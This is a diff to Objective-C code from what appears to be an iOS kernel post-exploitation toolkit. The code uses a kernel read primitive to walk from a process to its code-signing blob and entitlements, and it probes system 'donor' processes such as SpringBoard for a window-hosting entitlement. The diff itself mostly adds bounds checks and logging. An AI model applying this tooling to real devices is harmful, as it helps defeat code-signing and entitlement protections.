@@ -39,6 +39,10 @@ enum {
     KREHOCSBlobReadSize = 0x180,
     KREHOReadOnlySize = 0xF0,
     KREHOEntitlementsObjectSize = 0x28,
+    KREHOMaxKernelReadSize = 0x40000,
+    KREHOMaxNSDataLength = 0x40000,
+    KREHOMaxCSOpsEntitlementsSize = 0x100000,
+    KREHOMaxCStringLength = 256,
 };
 
 static NSString *const KREHOWindowHostingEntitlement =
@@ -202,7 +206,24 @@ static BOOL KREHODecodePointer(uint64_t raw, KREHOPointer *out) {
     return YES;
 }
 
+// Accepts 42-bit kernel logical pointers (tagged or untagged) and the
+// 0xfffffd... physical-aperture range, but never user-space pointers.
+static BOOL KREHOIsKernelAddress(uint64_t address) {
+    if (!address || address == UINT64_MAX) return NO;
+    uint64_t normalized = address | 0x0f00000000000000ULL;
+    return (normalized & 0xffff800000000000ULL) == 0xffff800000000000ULL;
+}
+
+// Every kernel read goes through this single gate: canonical kernel address,
+// no integer overflow across the range, and a hard upper bound on the size.
 static BOOL KREHORead(uint64_t address, void *buffer, size_t size) {
+    if (!buffer || size == 0 || size > KREHOMaxKernelReadSize) return NO;
+    uint64_t end = 0;
+    if (!KREHOIsKernelAddress(address) ||
+        __builtin_add_overflow(address, (uint64_t)size - 1, &end) ||
+        !KREHOIsKernelAddress(end)) {
+        return NO;
+    }
     return krw_kreadbuf(address, buffer, size) == KRWStatusOK;
 }
 
@@ -218,6 +239,7 @@ static BOOL KREHOFollowRaw64(uint64_t address, KREHOPointer *out) {
 
 static NSString *KREHOReadCString(uint64_t address, size_t maxLength) {
     if (!address || maxLength == 0) return @"";
+    if (maxLength > KREHOMaxCStringLength) maxLength = KREHOMaxCStringLength;
     NSMutableData *data = [NSMutableData dataWithLength:maxLength];
     if (!KREHORead(address, data.mutableBytes, maxLength)) return @"";
     const char *bytes = data.bytes;
@@ -230,7 +252,7 @@ static NSString *KREHOReadCString(uint64_t address, size_t maxLength) {
 }
 
 static NSData *KREHOReadData(uint64_t address, size_t length) {
-    if (!address || length == 0 || length > (1u << 20)) return nil;
+    if (!address || length == 0 || length > KREHOMaxNSDataLength) return nil;
     NSMutableData *data = [NSMutableData dataWithLength:length];
     if (!KREHORead(address, data.mutableBytes, length)) return nil;
     return [data copy];
@@ -274,7 +296,8 @@ static NSString *KREHOCSOPSEntitlementsXML(pid_t pid, int *outRC,
         // A too-small buffer returns ERANGE and reports the required size in
         // the first 8 bytes; retry once with that size when it is sane.
         uint32_t needed = KREHOBe32(buffer + 4);
-        if (savedErrno == ERANGE && needed > 8 && needed < (8u << 20)) {
+        if (savedErrno == ERANGE && needed > 8 &&
+            needed <= (uint32_t)KREHOMaxCSOpsEntitlementsSize) {
             uint8_t *retry = realloc(buffer, needed);
             if (retry) {
                 buffer = retry;
@@ -287,7 +310,7 @@ static NSString *KREHOCSOPSEntitlementsXML(pid_t pid, int *outRC,
             }
         }
     }
-    if (rc == 0) {
+    if (rc == 0 && capacity >= 8) {
         uint32_t length = KREHOBe32(buffer + 4);
         if (length > 8 && length <= capacity) {
             result = [[NSString alloc] initWithBytes:buffer + 8
@@ -320,9 +343,21 @@ typedef struct {
     KREHOPointer csBlob;
 } KREHOChain;
 
-static BOOL KREHOResolveVnodeToCSBlob(KREHOPointer vnode, KREHOChain *chain) {
+static BOOL KREHOResolveVnodeToCSBlob(KREHOPointer vnode, KREHOChain *chain,
+                                     KRELogBlock stepLog) {
     uint8_t vnodeBytes[0x220];
-    if (!KREHORead(vnode.access, vnodeBytes, sizeof(vnodeBytes))) return NO;
+    if (stepLog) {
+        KREHostedEmit(stepLog,
+            @"step 3/7: read vnode @0x%016llx (0x220 bytes)",
+            vnode.access);
+    }
+    if (!KREHORead(vnode.access, vnodeBytes, sizeof(vnodeBytes))) {
+        if (stepLog) {
+            KREHostedEmit(stepLog,
+                @"step 3/7: vnode read failed @0x%016llx", vnode.access);
+        }
+        return NO;
+    }
     for (uint32_t off = 0x8; off + 8 <= sizeof(vnodeBytes); off += 8) {
         uint64_t raw = 0;
         memcpy(&raw, vnodeBytes + off, sizeof(raw));
@@ -337,11 +372,21 @@ static BOOL KREHOResolveVnodeToCSBlob(KREHOPointer vnode, KREHOChain *chain) {
         KREHOPointer csBlob;
         if (!KREHODecodePointer(*(uint64_t *)(ubcBytes + KREHOUbcInfoCsBlobsOffset),
                                 &csBlob)) continue;
+        if (stepLog) {
+            KREHostedEmit(stepLog,
+                @"step 4/7: ubc_info @0x%016llx (vnode+0x%x) verified; reading cs_blob @0x%016llx",
+                ubc.access, off, csBlob.access);
+        }
         uint8_t blobHead[0x20];
         if (!KREHORead(csBlob.access, blobHead, sizeof(blobHead))) continue;
         KREHOPointer csbVnode;
         if (!KREHODecodePointer(*(uint64_t *)(blobHead + 8), &csbVnode) ||
             csbVnode.canonical != vnode.canonical) continue;
+        if (stepLog) {
+            KREHostedEmit(stepLog,
+                @"step 5/7: cs_blob @0x%016llx verified (cs_blob+0x08 == vnode)",
+                csBlob.canonical);
+        }
         chain->vnode = vnode;
         chain->vnodeUbcInfoOffset = off;
         chain->ubcInfo = ubc;
@@ -349,29 +394,54 @@ static BOOL KREHOResolveVnodeToCSBlob(KREHOPointer vnode, KREHOChain *chain) {
         chain->csBlob = csBlob;
         return YES;
     }
+    if (stepLog) {
+        KREHostedEmit(stepLog,
+            @"step 3/7: no verified vnode->ubc_info->cs_blob chain in 0x220 vnode bytes @0x%016llx",
+            vnode.access);
+    }
     return NO;
 }
 
 static BOOL KREHOResolveProcChain(KREHOPointer proc, KREHOChain *chain,
-                                  NSString **error) {
+                                  NSString **error,
+                                  KRELogBlock stepLog) {
     memset(chain, 0, sizeof(*chain));
     chain->proc = proc;
+    if (stepLog) {
+        KREHostedEmit(stepLog,
+            @"step 2/7: read proc->p_textvp @0x%016llx (proc=0x%016llx)",
+            proc.access + KREHOProcTextVpOffset, proc.canonical);
+    }
     KREHOPointer textVp;
     if (KREHOFollowRaw64(proc.access + KREHOProcTextVpOffset, &textVp) &&
-        KREHOResolveVnodeToCSBlob(textVp, chain)) {
+        KREHOResolveVnodeToCSBlob(textVp, chain, stepLog)) {
         chain->textVp = textVp;
+        if (stepLog) {
+            KREHostedEmit(stepLog, @"step 2/7: p_textvp=0x%016llx",
+                          textVp.canonical);
+        }
         return YES;
     }
     // Fallback: scan proc fields around the expected p_textvp offset.
     uint8_t procBytes[0x120];
     const uint32_t scanStart = KREHOProcTextVpOffset - 0x40;
+    if (stepLog) {
+        KREHostedEmit(stepLog,
+            @"step 2/7: p_textvp direct offset 0x%x failed; scanning proc+0x%x (0x%zx bytes)",
+            KREHOProcTextVpOffset, scanStart, sizeof(procBytes));
+    }
     if (KREHORead(proc.access + scanStart, procBytes, sizeof(procBytes))) {
         for (uint32_t off = 0; off + 8 <= sizeof(procBytes); off += 8) {
             KREHOPointer candidate;
             if (!KREHODecodePointer(*(uint64_t *)(procBytes + off),
                                     &candidate)) continue;
-            if (KREHOResolveVnodeToCSBlob(candidate, chain)) {
+            if (KREHOResolveVnodeToCSBlob(candidate, chain, NULL)) {
                 chain->textVp = candidate;
+                if (stepLog) {
+                    KREHostedEmit(stepLog,
+                        @"step 2/7: p_textvp resolved via fallback 0x%x -> 0x%016llx",
+                        scanStart + off, candidate.canonical);
+                }
                 if (error) *error = [NSString stringWithFormat:
                     @"p_textvp resolved via fallback offset 0x%x (expected 0x%x)",
                     scanStart + off, KREHOProcTextVpOffset];
@@ -438,9 +508,17 @@ typedef struct {
     KREHOSelfEntitlements entitlements;
 } KREHOCSBlobInfo;
 
+static BOOL KREHORangeFits(uint64_t offset, uint64_t length,
+                           NSUInteger total) {
+    if (length == 0) return NO;
+    if (offset > (uint64_t)total) return NO;
+    return length <= (uint64_t)total - offset;
+}
+
 static BOOL KREHOInspectCSBlob(KREHOChain *chain, KREHOCSBlobInfo *info,
                                NSData **outSuperblob, NSData **outXML,
-                               NSData **outDER, NSString **error) {
+                               NSData **outDER, NSString **error,
+                               KRELogBlock stepLog) {
     memset(info, 0, sizeof(*info));
     info->csBlob = chain->csBlob;
     info->vnode = chain->vnode;
@@ -448,9 +526,17 @@ static BOOL KREHOInspectCSBlob(KREHOChain *chain, KREHOCSBlobInfo *info,
     if (outXML) *outXML = nil;
     if (outDER) *outDER = nil;
 
+    if (stepLog) {
+        KREHostedEmit(stepLog,
+            @"step 6/7: read cs_blob @0x%016llx (0x%x bytes)",
+            chain->csBlob.access, KREHOCSBlobReadSize);
+    }
     uint8_t blobBytes[KREHOCSBlobReadSize];
     if (!KREHORead(chain->csBlob.access, blobBytes, sizeof(blobBytes))) {
         if (error) *error = @"cs_blob read failed";
+        if (stepLog) {
+            KREHostedEmit(stepLog, @"step 6/7: cs_blob read failed");
+        }
         return NO;
     }
 
@@ -464,7 +550,8 @@ static BOOL KREHOInspectCSBlob(KREHOChain *chain, KREHOCSBlobInfo *info,
         if (!KREHORead(candidate.access, head, sizeof(head))) continue;
         uint32_t magic = KREHOBe32(head);
         uint32_t length = KREHOBe32(head + 4);
-        if (magic == 0xfade0cc0 && length >= 12 && length <= (1u << 20)) {
+        if (magic == 0xfade0cc0 && length >= 12 &&
+            length <= (uint32_t)KREHOMaxNSDataLength) {
             info->memKaddr = candidate;
             info->memKaddrFieldOffset = off;
             info->superblobLength = length;
@@ -473,10 +560,26 @@ static BOOL KREHOInspectCSBlob(KREHOChain *chain, KREHOCSBlobInfo *info,
     }
     if (info->superblobLength == 0) {
         if (error) *error = @"cs_blob superblob pointer not found";
+        if (stepLog) {
+            KREHostedEmit(stepLog,
+                @"step 6/7: cs_blob superblob pointer not found");
+        }
         return NO;
     }
+    if (stepLog) {
+        KREHostedEmit(stepLog,
+            @"step 6/7: csb_mem_kaddr@+0x%x=0x%016llx superblob_len=%u",
+            info->memKaddrFieldOffset, info->memKaddr.canonical,
+            info->superblobLength);
+    }
     uint64_t memLo = info->memKaddr.canonical;
-    uint64_t memHi = memLo + info->superblobLength;
+    uint64_t memHi = 0;
+    if (__builtin_add_overflow(memLo, (uint64_t)info->superblobLength,
+                               &memHi) ||
+        memHi <= memLo) {
+        if (error) *error = @"superblob range overflows";
+        return NO;
+    }
 
     // 2. Find embedded blob pointers + OSEntitlements object candidate.
     for (uint32_t off = 0x18; off + 8 <= sizeof(blobBytes); off += 8) {
@@ -492,9 +595,19 @@ static BOOL KREHOInspectCSBlob(KREHOChain *chain, KREHOCSBlobInfo *info,
             if (magic == 0xfade7171) {
                 info->xmlBlobPtr = raw;
                 info->xmlBlobFieldOffset = off;
+                if (stepLog) {
+                    KREHostedEmit(stepLog,
+                        @"step 6/7: cs_blob+0x%x XML blob @0x%016llx",
+                        off, candidate.canonical);
+                }
             } else if (magic == 0xfade7172) {
                 info->derBlobPtr = raw;
                 info->derBlobFieldOffset = off;
+                if (stepLog) {
+                    KREHostedEmit(stepLog,
+                        @"step 6/7: cs_blob+0x%x DER blob @0x%016llx",
+                        off, candidate.canonical);
+                }
             } else if (magic == 0xfade0c02) {
                 info->cdBlobPtr = raw;
                 info->cdBlobFieldOffset = off;
@@ -508,41 +621,89 @@ static BOOL KREHOInspectCSBlob(KREHOChain *chain, KREHOCSBlobInfo *info,
         if (KREHOCheckEntitlementsCandidate(candidate, &ents)) {
             info->entitlements = ents;
             info->csbEntitlementsFieldOffset = off;
+            if (stepLog) {
+                KREHostedEmit(stepLog,
+                    @"step 6/7: OSEntitlements at cs_blob+0x%x H=0x%016llx R=0x%016llx rawR=0x%016llx owner=0x%016llx",
+                    off, ents.H.canonical, ents.R.canonical,
+                    ents.hReadOnlyRaw, ents.ownerRaw);
+            }
         }
     }
 
-    // 3. Read and parse the superblob.
+    // 3. Read and parse the superblob. Every offset/length pair is checked
+    // with overflow-safe arithmetic before any byte is read or any NSRange or
+    // NSData is created; count is capped to the index area.
     NSData *superblob = KREHOReadData(info->memKaddr.access,
                                       info->superblobLength);
     if (!superblob) {
         if (error) *error = @"superblob read failed";
+        if (stepLog) {
+            KREHostedEmit(stepLog, @"step 6/7: superblob read failed");
+        }
         return NO;
     }
     if (outSuperblob) *outSuperblob = superblob;
+    if (superblob.length < 12) {
+        if (error) *error = @"superblob shorter than its header";
+        return NO;
+    }
     const uint8_t *sb = superblob.bytes;
     uint32_t count = KREHOBe32(sb + 8);
+    uint64_t maxCount = ((uint64_t)superblob.length - 12ULL) / 8ULL;
+    if ((uint64_t)count > maxCount) {
+        if (error) {
+            *error = [NSString stringWithFormat:
+                @"superblob count %u exceeds index capacity %llu (len=%lu)",
+                count, maxCount, (unsigned long)superblob.length];
+        }
+        if (stepLog) {
+            KREHostedEmit(stepLog,
+                @"step 6/7: malformed superblob count=%u max=%llu len=%lu",
+                count, maxCount, (unsigned long)superblob.length);
+        }
+        return NO;
+    }
+    if (stepLog) {
+        KREHostedEmit(stepLog,
+            @"step 6/7: superblob len=%lu count=%u (validated)",
+            (unsigned long)superblob.length, count);
+    }
     for (uint32_t i = 0; i < count; ++i) {
-        uint32_t indexOffset = 12 + i * 8;
-        if (indexOffset + 8 > superblob.length) break;
+        uint64_t indexOffset = 12ULL + (uint64_t)i * 8ULL;
+        if (!KREHORangeFits(indexOffset, 8, superblob.length)) break;
         uint32_t type = KREHOBe32(sb + indexOffset);
         uint32_t offset = KREHOBe32(sb + indexOffset + 4);
-        if (offset + 8 > superblob.length) continue;
+        if (!KREHORangeFits(offset, 8, superblob.length)) {
+            if (stepLog) {
+                KREHostedEmit(stepLog,
+                    @"step 6/7: superblob[%u] invalid offset=%u (skipped)",
+                    i, offset);
+            }
+            continue;
+        }
         uint32_t blobMagic = KREHOBe32(sb + offset);
         uint32_t blobLength = KREHOBe32(sb + offset + 4);
-        if (blobLength < 8 || offset + blobLength > superblob.length)
+        if (blobLength < 8 ||
+            !KREHORangeFits(offset, blobLength, superblob.length)) {
+            if (stepLog) {
+                KREHostedEmit(stepLog,
+                    @"step 6/7: superblob[%u] invalid length=%u offset=%u (skipped)",
+                    i, blobLength, offset);
+            }
             continue;
-        NSData *blob = [superblob subdataWithRange:
-            NSMakeRange(offset, blobLength)];
-        if (type == 5 || blobMagic == 0xfade7171) {
-            NSData *xml = [superblob subdataWithRange:
-                NSMakeRange(offset + 8, blobLength - 8)];
-            if (outXML) *outXML = xml;
-        } else if (type == 7 || blobMagic == 0xfade7172) {
-            NSData *der = [superblob subdataWithRange:
-                NSMakeRange(offset + 8, blobLength - 8)];
-            if (outDER) *outDER = der;
         }
-        (void)blob;
+        if (stepLog) {
+            KREHostedEmit(stepLog,
+                @"step 6/7: superblob[%u] type=%u magic=0x%08x offset=%u len=%u",
+                i, type, blobMagic, offset, blobLength);
+        }
+        NSRange payloadRange = NSMakeRange((NSUInteger)offset + 8,
+                                           (NSUInteger)blobLength - 8);
+        if (type == 5 || blobMagic == 0xfade7171) {
+            if (outXML) *outXML = [superblob subdataWithRange:payloadRange];
+        } else if (type == 7 || blobMagic == 0xfade7172) {
+            if (outDER) *outDER = [superblob subdataWithRange:payloadRange];
+        }
     }
     info->valid = YES;
     return YES;
@@ -751,13 +912,17 @@ static NSString *KREHOKeySummary(NSDictionary *probe) {
 // Process-level probe
 // ---------------------------------------------------------------------------
 
-static NSDictionary<NSString *, id> *KREHOProbePID(
+static NSDictionary<NSString *, id> *KREHOProbePIDInner(
     NSString *processName, pid_t pid, uint64_t procCanonicalHint,
     uint64_t procAccessHint, KRELogBlock log, BOOL logDetails,
     KREHOCSBlobInfo *outBlobInfo, KREHOChain *outChain) {
     NSMutableDictionary *result = [NSMutableDictionary dictionary];
     result[@"name"] = processName ?: @"?";
     result[@"pid"] = @(pid);
+    if (pid <= 0 || pid > 99999) {
+        result[@"error"] = @"invalid pid";
+        return result;
+    }
 
     KREHOPointer proc;
     if (procCanonicalHint && procAccessHint) {
@@ -765,22 +930,43 @@ static NSDictionary<NSString *, id> *KREHOProbePID(
         proc.canonical = procCanonicalHint;
         proc.access = procAccessHint;
     } else {
+        if (logDetails) {
+            KREHostedEmit(log, @"[%@ pid=%d] step 2/7: resolve proc",
+                          processName ?: @"?", pid);
+        }
         uint64_t procAddress = 0;
         NSString *resolveError = nil;
         if (!RCDemoResolveProcByPID(pid, &procAddress, &resolveError) ||
             !KREHODecodePointer(procAddress, &proc)) {
             result[@"error"] = [NSString stringWithFormat:
                 @"proc resolution failed: %@", resolveError ?: @"unknown"];
+            if (logDetails) {
+                KREHostedEmit(log, @"[%@ pid=%d] step 2/7 failed: %@",
+                              processName ?: @"?", pid, result[@"error"]);
+            }
             return result;
         }
     }
     result[@"proc"] = KREHOHex(proc.canonical);
+    if (logDetails) {
+        KREHostedEmit(log, @"[%@ pid=%d] step 2/7: proc=%@",
+                      processName ?: @"?", pid, KREHOHex(proc.canonical));
+    }
 
     KREHOChain chain;
     NSString *chainError = nil;
-    if (!KREHOResolveProcChain(proc, &chain, &chainError)) {
+    if (!KREHOResolveProcChain(proc, &chain, &chainError,
+                               logDetails ? log : NULL)) {
         result[@"error"] = chainError ?: @"chain resolution failed";
+        if (logDetails) {
+            KREHostedEmit(log, @"[%@ pid=%d] cs_blob chain failed: %@",
+                          processName ?: @"?", pid, result[@"error"]);
+        }
         return result;
+    }
+    if (chainError.length && logDetails) {
+        KREHostedEmit(log, @"[%@ pid=%d] warning: %@",
+                      processName ?: @"?", pid, chainError);
     }
     result[@"p_textvp"] = KREHOHex(chain.textVp.canonical);
     result[@"vnode"] = KREHOHex(chain.vnode.canonical);
@@ -800,9 +986,17 @@ static NSDictionary<NSString *, id> *KREHOProbePID(
     KREHOCSBlobInfo info;
     NSData *superblob = nil, *xml = nil, *der = nil;
     NSString *inspectError = nil;
+    if (logDetails) {
+        KREHostedEmit(log, @"[%@ pid=%d] step 6/7: inspect cs_blob",
+                      processName ?: @"?", pid);
+    }
     if (!KREHOInspectCSBlob(&chain, &info, &superblob, &xml, &der,
-                            &inspectError)) {
+                            &inspectError, logDetails ? log : NULL)) {
         result[@"error"] = inspectError ?: @"cs_blob inspection failed";
+        if (logDetails) {
+            KREHostedEmit(log, @"[%@ pid=%d] cs_blob inspection failed: %@",
+                          processName ?: @"?", pid, result[@"error"]);
+        }
         return result;
     }
     if (outBlobInfo) *outBlobInfo = info;
@@ -838,8 +1032,14 @@ static NSDictionary<NSString *, id> *KREHOProbePID(
         if (xml.length) {
             NSString *xmlString = [[NSString alloc] initWithData:xml
                                                          encoding:NSUTF8StringEncoding];
-            KREHostedEmit(log, @"[%@] signature XML entitlements: %@",
-                          processName ?: @"?", xmlString ?: @"(non-utf8)");
+            NSString *preview = KREHostedOneLine(xmlString ?: @"(non-utf8)");
+            if (preview.length > 1200) {
+                preview = [[preview substringToIndex:1200]
+                    stringByAppendingString:@"...(truncated)"];
+            }
+            KREHostedEmit(log,
+                @"[%@] signature XML entitlements (%lu bytes): %@",
+                processName ?: @"?", (unsigned long)xml.length, preview);
         } else {
             KREHostedEmit(log, @"[%@] signature has no XML entitlements blob",
                           processName ?: @"?");
@@ -867,18 +1067,51 @@ static NSDictionary<NSString *, id> *KREHOProbePID(
     result[@"H_owner_raw"] = KREHOHex(info.entitlements.ownerRaw);
     if (logDetails) {
         KREHostedEmit(log,
-            @"[%@] OSEntitlements H=%@ R=%@ (H+0x%x raw=%@ R->owner=%@)",
+            @"[%@] step 6/7: OSEntitlements H=%@ R=%@ (H+0x%x raw=%@ R->owner=%@)",
             processName ?: @"?", KREHOHex(info.entitlements.H.canonical),
             KREHOHex(info.entitlements.R.canonical),
             info.entitlements.hReadOnlyFieldOffset,
             KREHOHex(info.entitlements.hReadOnlyRaw),
             KREHOHex(info.entitlements.ownerRaw));
+        KREHostedEmit(log,
+            @"[%@] step 6/7: read OSEntitlementsReadOnly @0x%016llx (0x%x bytes)",
+            processName ?: @"?", info.entitlements.R.access,
+            KREHOReadOnlySize);
     }
     NSDictionary *rInfo = KREHOInspectReadOnly(info.entitlements.R, log,
                                                logDetails);
     result[@"readonly"] = rInfo;
     result[@"has_hosting_key"] = rInfo[@"has_hosting_key"] ?: @NO;
+    if (logDetails) {
+        KREHostedEmit(log,
+            @"[%@] step 6/7 done: R owner=%@ der_len=%@ blob_e0_len=%@ has_hosting_key=%d %@",
+            processName ?: @"?", rInfo[@"owner_raw"] ?: @"-",
+            rInfo[@"der_length"] ?: @0, rInfo[@"blob_e0_length"] ?: @0,
+            [rInfo[@"has_hosting_key"] boolValue] ? 1 : 0,
+            KREHOKeySummary(result));
+    }
     return result;
+}
+
+static NSDictionary<NSString *, id> *KREHOProbePID(
+    NSString *processName, pid_t pid, uint64_t procCanonicalHint,
+    uint64_t procAccessHint, KRELogBlock log, BOOL logDetails,
+    KREHOCSBlobInfo *outBlobInfo, KREHOChain *outChain) {
+    @try {
+        return KREHOProbePIDInner(processName, pid, procCanonicalHint,
+                                  procAccessHint, log, logDetails,
+                                  outBlobInfo, outChain);
+    } @catch (NSException *exception) {
+        NSString *message = [NSString stringWithFormat:
+            @"probe exception %@: %@", exception.name,
+            exception.reason ?: @"(no reason)"];
+        if (logDetails) {
+            KREHostedEmit(log, @"[%@ pid=%d] %@", processName ?: @"?", pid,
+                          message);
+        }
+        return @{@"name": processName ?: @"?", @"pid": @(pid),
+                 @"error": message};
+    }
 }
 
 static NSDictionary<NSString *, id> *KREHOProbeSelf(KRELogBlock log,
@@ -917,93 +1150,194 @@ NSDictionary<NSString *, id> *KREEntitlementProbe(KRELogBlock log,
         return nil;
     }
     KREHostedEmit(log,
-        @"=== Entitlement probe begin (pid=%d) log=%@ ===",
+        @"=== Entitlement probe (self only, read-only) begin pid=%d log=%@ ===",
         getpid(), KREHostedLogPath());
     NSMutableDictionary *result = [NSMutableDictionary dictionary];
+    result[@"scope"] = @"self_only";
     result[@"log_path"] = KREHostedLogPath();
 
-    uint32_t csFlags = KREHOCSOPSStatusFlags(getpid());
-    int csopsRC = 0, csopsErrno = 0;
-    NSString *selfXML = KREHOCSOPSEntitlementsXML(getpid(), &csopsRC, &csopsErrno);
-    KREHostedEmit(log,
-        @"csops self: cs_flags=0x%08x entitlements_rc=%d errno=%d xml_len=%lu",
-        csFlags, csopsRC, csopsErrno, (unsigned long)selfXML.length);
-    if (selfXML.length) {
-        KREHostedEmit(log, @"csops self XML: %@",
-                      KREHostedOneLine([selfXML substringToIndex:
-                          MIN((NSUInteger)800, selfXML.length)]));
-    }
-    result[@"cs_flags"] = @(csFlags);
-    result[@"csops_entitlements_rc"] = @(csopsRC);
-    result[@"csops_entitlements_errno"] = @(csopsErrno);
-    result[@"csops_xml"] = selfXML ?: @"";
-
-    NSString *probeError = nil;
-    KREHOCSBlobInfo selfBlob;
-    KREHOChain selfChain;
-    memset(&selfBlob, 0, sizeof(selfBlob));
-    memset(&selfChain, 0, sizeof(selfChain));
-    NSDictionary *selfProbe = KREHOProbeSelf(log, YES, &selfBlob, &selfChain,
-                                             &probeError);
-    result[@"self_probe"] = selfProbe ?: @{};
-    if (!selfProbe) {
-        NSString *message = probeError ?: @"self probe failed";
-        if (error) *error = message;
-        KREHostedEmit(log, @"probe failed: %@", message);
-        return result;
-    }
-
-    // Probe common donor processes for the window-hosting entitlement.
-    NSMutableArray<NSDictionary *> *donorProbes = [NSMutableArray array];
-    NSString *listError = nil;
-    NSArray<NSDictionary<NSString *, id> *> *processes =
-        KRESnapshotProcesses(&listError);
-    if (!processes) {
-        KREHostedEmit(log, @"process list failed: %@", listError ?: @"unknown");
-    } else {
-        NSDictionary<NSString *, NSNumber *> *pidByName = @{};
-        NSMutableDictionary *pids = [NSMutableDictionary dictionary];
-        for (NSDictionary *process in processes) {
-            NSString *name = process[@"name"];
-            NSNumber *pid = process[@"pid"];
-            if (name.length && pid) pids[name] = pid;
+    @try {
+        KREHostedEmit(log,
+            @"step 1/7: csops self (cs_flags + CS_OPS_ENTITLEMENTS_BLOB, initial=64KiB max=%u)",
+            (unsigned)KREHOMaxCSOpsEntitlementsSize);
+        uint32_t csFlags = KREHOCSOPSStatusFlags(getpid());
+        int csopsRC = 0, csopsErrno = 0;
+        NSString *selfXML = KREHOCSOPSEntitlementsXML(getpid(), &csopsRC,
+                                                     &csopsErrno);
+        BOOL csopsKey =
+            [selfXML containsString:KREHOWindowHostingEntitlement];
+        KREHostedEmit(log,
+            @"step 1/7 done: cs_flags=0x%08x rc=%d errno=%d xml_len=%lu hostingKey=%d",
+            csFlags, csopsRC, csopsErrno, (unsigned long)selfXML.length,
+            csopsKey ? 1 : 0);
+        if (selfXML.length) {
+            KREHostedEmit(log, @"csops self XML: %@",
+                          KREHostedOneLine([selfXML substringToIndex:
+                              MIN((NSUInteger)800, selfXML.length)]));
         }
-        pidByName = pids;
-        NSArray<NSString *> *names = @[
-            @"assistivetouchd", @"AccessibilityUIServer", @"axassetsd",
-            @"SpringBoard", @"backboardd", @"Preferences",
-        ];
-        for (NSString *name in names) {
-            NSNumber *pidNumber = pidByName[name];
-            if (!pidNumber) {
-                [donorProbes addObject:@{@"name": name,
-                    @"running": @NO}];
-                KREHostedEmit(log, @"donor probe %@: not running", name);
-                continue;
-            }
-            NSDictionary *probe = KREHOProbePID(name, pidNumber.intValue,
-                                                0, 0, log, NO, NULL, NULL);
-            int rc = 0, err = 0;
-            NSString *xml = KREHOCSOPSEntitlementsXML(pidNumber.intValue, &rc, &err);
-            NSMutableDictionary *entry = [probe mutableCopy] ?: [NSMutableDictionary dictionary];
-            entry[@"running"] = @YES;
-            entry[@"csops_rc"] = @(rc);
-            entry[@"csops_errno"] = @(err);
-            entry[@"csops_has_hosting_key"] =
-                @([xml containsString:KREHOWindowHostingEntitlement]);
-            [donorProbes addObject:entry];
+        result[@"cs_flags"] = @(csFlags);
+        result[@"csops_entitlements_rc"] = @(csopsRC);
+        result[@"csops_entitlements_errno"] = @(csopsErrno);
+        result[@"csops_xml"] = selfXML ?: @"";
+
+        KREHostedEmit(log,
+            @"step 2/7: resolve self proc -> p_textvp -> vnode -> ubc_info -> cs_blob -> OSEntitlements H/R (no process snapshot, no donor scan)");
+        NSString *probeError = nil;
+        KREHOCSBlobInfo selfBlob;
+        KREHOChain selfChain;
+        memset(&selfBlob, 0, sizeof(selfBlob));
+        memset(&selfChain, 0, sizeof(selfChain));
+        NSDictionary *selfProbe = KREHOProbeSelf(log, YES, &selfBlob,
+                                                  &selfChain, &probeError);
+        result[@"self_probe"] = selfProbe ?: @{};
+        if (!selfProbe) {
+            NSString *message = probeError ?: @"self probe failed";
+            if (error) *error = message;
+            result[@"error"] = message;
+            KREHostedEmit(log, @"self probe failed: %@", message);
+        } else if (![selfProbe[@"has_osentitlements"] boolValue]) {
+            NSString *message = selfProbe[@"error"] ?:
+                @"self OSEntitlements object not found";
+            if (error) *error = message;
+            result[@"error"] = message;
+            KREHostedEmit(log, @"self probe incomplete: %@", message);
+        } else {
+            result[@"self_H"] = selfProbe[@"H"] ?: @"";
+            result[@"self_R"] = selfProbe[@"R"] ?: @"";
+            result[@"self_has_hosting_key"] =
+                selfProbe[@"has_hosting_key"] ?: @NO;
             KREHostedEmit(log,
-                @"donor probe %@ pid=%d: hasH=%d hasKey=%d csopsKey=%d csops_rc=%d errno=%d H=%@ R=%@ %@",
-                name, pidNumber.intValue,
-                [probe[@"has_osentitlements"] boolValue],
-                [probe[@"has_hosting_key"] boolValue],
-                [entry[@"csops_has_hosting_key"] boolValue], rc, err,
-                probe[@"H"] ?: @"-", probe[@"R"] ?: @"-",
-                KREHOKeySummary(probe));
+                @"step 6/7 done: self cs_blob=%@ H=%@ R=%@ has_hosting_key=%d",
+                selfProbe[@"cs_blob"] ?: @"-",
+                selfProbe[@"H"] ?: @"-", selfProbe[@"R"] ?: @"-",
+                [selfProbe[@"has_hosting_key"] boolValue] ? 1 : 0);
         }
+
+        KREHostedEmit(log,
+            @"step 7/7: csops self CS_OPS_ENTITLEMENTS_BLOB after self probe");
+        int finalRC = 0, finalErrno = 0;
+        NSString *finalXML = KREHOCSOPSEntitlementsXML(getpid(), &finalRC,
+                                                      &finalErrno);
+        BOOL finalKey =
+            [finalXML containsString:KREHOWindowHostingEntitlement];
+        result[@"csops_xml_after"] = finalXML ?: @"";
+        result[@"csops_after_rc"] = @(finalRC);
+        result[@"csops_after_errno"] = @(finalErrno);
+        KREHostedEmit(log,
+            @"step 7/7 done: csops after rc=%d errno=%d xml_len=%lu hostingKey=%d",
+            finalRC, finalErrno, (unsigned long)finalXML.length,
+            finalKey ? 1 : 0);
+        if (finalXML.length) {
+            KREHostedEmit(log, @"csops self XML after: %@",
+                          KREHostedOneLine([finalXML substringToIndex:
+                              MIN((NSUInteger)800, finalXML.length)]));
+        }
+    } @catch (NSException *exception) {
+        NSString *message = [NSString stringWithFormat:
+            @"probe exception %@: %@", exception.name,
+            exception.reason ?: @"(no reason)"];
+        if (error) *error = message;
+        result[@"error"] = message;
+        result[@"exception"] = message;
+        KREHostedEmit(log, @"probe FAILED (exception caught): %@", message);
+    }
+    KREHostedEmit(log, @"=== Entitlement probe (self only) end ===");
+    return result;
+}
+
+NSDictionary<NSString *, id> *KREEntitlementProbeDonors(KRELogBlock log,
+                                                        NSString **error) {
+    if (error) *error = nil;
+    if (!krw_is_ready()) {
+        NSString *message = @"KRW is not initialized; run the exploit first";
+        if (error) *error = message;
+        KREHostedEmit(log, @"donor probe refused: %@", message);
+        return nil;
+    }
+    KREHostedEmit(log, @"=== Donor probe (read-only) begin pid=%d log=%@ ===",
+                  getpid(), KREHostedLogPath());
+    NSMutableDictionary *result = [NSMutableDictionary dictionary];
+    result[@"scope"] = @"donors";
+    result[@"log_path"] = KREHostedLogPath();
+    NSMutableArray<NSDictionary *> *donorProbes = [NSMutableArray array];
+
+    @try {
+        NSString *listError = nil;
+        KREHostedEmit(log, @"donor probe: snapshot processes begin");
